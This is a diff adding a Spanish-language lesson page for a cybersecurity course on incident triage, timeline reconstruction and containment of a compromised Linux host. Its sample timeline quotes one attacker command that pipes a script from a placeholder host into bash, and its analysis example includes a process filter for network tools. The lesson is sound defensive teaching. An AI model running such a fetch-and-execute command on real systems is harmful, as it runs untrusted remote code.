@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Detección, análisis y contención - Curso Completo de Ciberseguridad</title>
+<link rel="stylesheet" href="../../../../assets/css/style.css">
+</head>
+<body class="lesson-page">
+<header class="lesson-topbar">
+  <span class="course-name">Curso Completo de Ciberseguridad</span>
+  <span class="lesson-tag">Módulo 6 · Respuesta a incidentes y forense</span>
+</header>
+<main class="lesson-content">
+<h1>Detección, análisis y contención</h1>
+<p class="lead">Esta es la fase donde el incidente se vuelve real: una alerta se confirma, se determina el alcance y se ejecuta la contención para frenar el daño. En esta lección vas a aprender a triagear señales, construir un timeline y tomar decisiones de contención con tiempo en contra.</p>
+<blockquote>En la contención, cada hora cuenta. El objetivo no es entender todo el incidente de inmediato, sino frenar la propagación lo antes posible y después investigar con calma.</blockquote>
+
+<h2>De la alerta al incidente: el triage</h2>
+<p>El triage es el proceso de decidir si una alerta es real, relevante y urgente. No toda alerta es un incidente: muchas son falsos positivos o ruido sin impacto. La decisión de triage responde tres preguntas: ¿es real?, ¿afecta algo importante?, ¿está pasando ahora o pasó hace tiempo?</p>
+<p>El triage mal hecho tiene dos fallas opuestas: escalar todo (y ahogar al equipo de respuesta) o descartar todo rápido (y perder el incidente real). La práctica y los criterios documentados enseñan a encontrar el equilibrio.</p>
+
+<h3>Niveles de severidad</h3>
+<table>
+<thead>
+<tr><th>Severidad</th><th>Características</th><th>Acción típica</th></tr>
+</thead>
+<tbody>
+<tr><td>SEV-1 (crítico)</td><td>Servicio principal caído o datos comprometidos en curso</td><td>Respuesta inmediata, equipo completo</td></tr>
+<tr><td>SEV-2 (alto)</td><td>Host comprometido confirmado, sin datos sensibles</td><td>Contención en horas</td></tr>
+<tr><td>SEV-3 (medio)</td><td>Sospecha concreta, no confirmada</td><td>Investigación en 24-48 horas</td></tr>
+<tr><td>SEV-4 (bajo)</td><td>Ruido, falso positivo, low and slow</td><td>Triage documentado, sin escalar</td></tr>
+</tbody>
+</table>
+<p>La severidad puede subir o bajar durante la investigación: un SEV-3 que termina siendo un host comprometido pasa a SEV-2. Cambiar la severidad es parte del trabajo y se registra en el ticket con el motivo del cambio.</p>
+
+<h2>Análisis y construcción del timeline</h2>
+<p>El análisis reconstruye qué pasó, cuándo y cómo. El entregable central es el timeline: una lista cronológica de eventos con hora, fuente y evidencia. El timeline se construye con los logs, pero se valida cruzando fuentes: Sysmon con el proxy, firewall con DNS, y así.</p>
+<pre><code># Ejemplo de timeline con logs de Linux
+07:12:03 auth.log     "Accepted password for root from 203.0.113.10"
+07:12:31 bash history "curl http://malicioso.example/payload.sh | bash"
+07:13:02 syslog       "new outbound connection to 198.51.100.7:443"
+07:19:45 auth.log     "Accepted password for alicia from 203.0.113.10"</code></pre>
+<p>Un timeline bien armado responde solo las preguntas de gerencia: qué pasó, a qué hora, qué se afectó y qué hizo el equipo.</p>
+
+<h3>Validación cruzada de fuentes</h3>
+<p>Un evento aislado es una pista, dos fuentes que coinciden son una confirmación. Si el log del firewall muestra la conexión y el log del host muestra el proceso, tenés una cadena de evidencia sólida. El análisis siempre busca ese segundo testimonio antes de concluir.</p>
+
+<div class="callout tip">
+<strong class="tag">Tip</strong>
+Registrá el "tiempo de detección" y el "tiempo de contención" en el timeline. Son los dos números que va a pedir el informe final y los que miden la calidad de la respuesta.</div>
+
+<h2>Estrategias de contención</h2>
+<p>La contención puede ser de corto plazo (frenar ya, aunque sea tosco) y de largo plazo (dejar el sistema seguro de verdad). Las medidas típicas:</p>
+<ul>
+<li><strong>Aislar el host</strong>: desconectarlo de la red o segmentarlo con una regla de firewall.</li>
+<li><strong>Revocar credenciales</strong>: rotar contraseñas, tokens y sesiones activas.</li>
+<li><strong>Bloquear C2</strong>: en el firewall o el proxy, los dominios e IPs del servidor de mando.</li>
+<li><strong>Suspender cuentas</strong>: las cuentas comprometidas se deshabilitan hasta confirmar.</li>
+<li><strong>Congelar copias</strong>: antes de borrar nada, se preserva la evidencia.</li>
+</ul>
+<p>La contención de corto plazo puede ser brusca, pero nunca destructiva: el objetivo es frenar el daño dejando la evidencia intacta para el análisis que viene después.</p>
+<table>
+<thead>
+<tr><th>Medida</th><th>Cuándo se usa</th><th>Efecto</th></tr>
+</thead>
+<tbody>
+<tr><td>Aislar el host</td><td>Compromiso confirmado</td><td>Frena la propagación</td></tr>
+<tr><td>Revocar credenciales</td><td>Cuenta comprometida</td><td>Corta el acceso del atacante</td></tr>
+<tr><td>Bloquear C2 en el proxy</td><td>C2 activo</td><td>Corta el mando y control</td></tr>
+<tr><td>Suspender la cuenta</td><td>Cuenta en uso por el atacante</td><td>Congela el movimiento</td></tr>
+</tbody>
+</table>
+
+<div class="callout warn">
+<strong class="tag">Cuidado</strong>
+La decisión de "apagar el servidor" debe ponderarse: apagar frena el daño pero destruye evidencia volátil y puede complicar la recuperación. El default profesional es aislar de red sin apagar, y documentar la decisión si hay que apagar.
+</div>
+
+<div class="callout danger">
+<strong class="tag">Anti-patrón</strong>
+Ante un host comprometido, el administrador borra los logs, reinstala el sistema y "soluciona" el problema sin investigar. Resultado: el atacante vuelve a entrar por la misma puerta y no hay evidencia de cuánto tiempo estuvo adentro ni qué datos vio.
+<strong class="tag">Corrección</strong>
+Siempre se preserva evidencia antes de limpiar: copia forense del disco, captura de memoria y copia de logs. Recién después se reconstruye, y la investigación determina el alcance completo antes de dar por cerrado el incidente.
+</div>
+
+<h3>El criterio de descarte en el triage</h3>
+<p>Un buen triage sabe cuándo cerrar: descartar una alerta no es un fracaso, es una decisión documentada. Se descarta cuando hay evidencia de que el evento fue legítimo (prueba de un test, comportamiento normal, herramienta de administración conocida), y esa evidencia se escribe en el ticket.</p>
+<p>El descarte sin fundamento es el verdadero peligro: "no parece nada" sin mirar los logs. La regla es simple: todo descarte necesita una evidencia que lo respalde, igual que todo escalamiento. Ese hábito separa al analista que triagea del que adivina.</p>
+
+<h2>Ejemplo completo</h2>
+<p>Secuencia real de análisis de un host comprometido con Linux, con los comandos que correría el analista:</p>
+<pre><code># 1. Procesos y conexiones activas
+ps aux | awk '$11 ~ /nc|curl|wget|bash/'
+ss -tunap | grep ESTAB
+
+# 2. Archivos recientes y ocultos
+find /tmp -type f -mtime -1 -ls
+ls -la /etc/cron* /etc/init.d
+
+# 3. Logs de autenticación
+journalctl -u sshd --since "2026-07-01" | grep -i "accepted"
+
+# 4. Preservar evidencia antes de limpiar
+sudo dcfldd if=/dev/sdb of=/mnt/evidencia/host-comprometido.img hash=sha256
+
+# 5. Contención: aislar con firewall (ejemplo UFW)
+sudo ufw deny out to any port 53
+sudo ufw deny out to any port 443</code></pre>
+<p>Después de aislar, el equipo reconstruye el host y continúa la investigación sobre la copia forense, sin tocar más el sistema original.</p>
+<p>La contención con firewall tiene un límite claro: se define qué queda bloqueado y cuánto tiempo. Un bloqueo eterno sin revisión puede romper servicios legítimos; por eso la regla se anota en el timeline con su fecha de revisión.</p>
+
+<h3>Quién decide qué se escala</h3>
+<p>El escalamiento tiene reglas claras: se escala cuando el incidente supera el nivel actual (host confirmado comprometido, datos sensibles, servicio crítico) o cuando el tiempo límite del SLA se acerca. Escalar no es admitir derrota: es pedir más recursos a tiempo.</p>
+<p>En la escalación se entrega un paquete, no una excusa: qué se vio, qué se descartó, qué se hizo y qué falta investigar. Un escalamiento con contexto le permite al nivel superior arrancar trabajando en vez de repetir el triage.</p>
+
+<h2>Cómo se hace en un trabajo real</h2>
+<ul>
+<li><strong>La contención se decide con el dueño del sistema</strong>: aislar un servidor de producción afecta al negocio; el Incident Commander coordina con el responsable del área.</li>
+<li><strong>Las acciones se registran con hora y autor</strong>: cada comando ejecutado queda en el timeline, incluso los errores, para que el informe sea completo.</li>
+<li><strong>Se preserva primero, se limpia después</strong>: la regla es innegociable y se repite en cada entrenamiento, aunque duela perder tiempo.</li>
+<li><strong>Se informa en corto y claro</strong>: gerencia no necesita el detalle técnico, necesita severidad, alcance y plan en una página.</li>
+<li><strong>Se vigila después de contener</strong>: el atacante puede haber dejado puertas traseras; el monitoreo intensivo dura varios días.</li>
+</ul>
+
+<h2>Mini ejercicio</h2>
+<ol>
+<li>Simulá una alerta de login fallido masivo en tu VM y triageala: definí su severidad y justificá la decisión.</li>
+<li>Armá un timeline de 5 eventos con logs reales de tu máquina, con hora, fuente y evidencia.</li>
+<li>Escribí 3 medidas de contención de corto plazo para un host comprometido.</li>
+<li>Redactá el orden correcto: preservar evidencia, aislar, investigar, reconstruir.</li>
+<li>Explicá por qué "apagar el servidor" no es la mejor primera acción.</li>
+</ol>
+<p class="lesson-end">Siguiente lección: Erradicación y recuperación.</p>
+</main>
+<footer class="lesson-nav">
+  <a id="prevLesson" class="nav-link prev">← Anterior</a>
+  <button id="markDone" class="btn-done">Marcar como completada</button>
+  <a id="nextLesson" class="nav-link next">Siguiente →</a>
+</footer>
+<script src="../../../../assets/js/lesson.js"></script>
+</body>
+</html>
